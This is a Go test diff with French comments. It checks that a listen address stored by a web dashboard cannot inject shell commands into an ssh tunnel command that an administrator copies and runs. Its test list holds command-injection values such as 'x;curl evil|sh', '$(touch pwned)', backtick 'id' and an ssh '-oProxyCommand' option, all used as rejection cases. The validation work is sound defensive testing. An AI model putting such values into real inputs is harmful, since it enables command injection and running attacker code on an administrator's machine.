@@ -29,6 +29,25 @@ func TestPasskeyTunnelUsesRunningPort(t *testing.T) {
 	if !strings.Contains(got, "ssh -L 8661:localhost:8661 serveur") {
 		t.Errorf("tunnel :\n%s", got)
 	}
+	// L'adresse publiée vient d'argonis-web : rien qu'un shell interprète n'entre dans la
+	// commande que l'administrateur colle (relecture QA 9). L'adresse de la configuration
+	// la remplace.
+	for _, evil := range []string{
+		"evil$(touch pwned):8484", "x;curl evil|sh #:1", "`id`:8484", "a b:8484", "-oProxyCommand=x:8484",
+		"127.0.0.1:0", "127.0.0.1:65536", "127.0.0.1:08484", "127.0.0.1:84;84", "127.0.0.1",
+	} {
+		if err := st.SetMeta(t.Context(), store.MetaWebListen, evil); err != nil {
+			t.Fatal(err)
+		}
+		if got := webListen(t.Context(), cfg, st); got != cfg.Listen {
+			t.Errorf("%q repris tel quel : %q", evil, got)
+		}
+	}
+	for _, ok := range []string{":8661", "0.0.0.0:8661", "[::]:8661", "[fd7a::5]:8661", "vpn.exemple.lan:8661"} {
+		if !plainListen(ok) {
+			t.Errorf("%q refusé", ok)
+		}
+	}
 }
 
 // Le tunnel proposé par « argonis passkey add » vise l'adresse où le dashboard écoute vraiment :
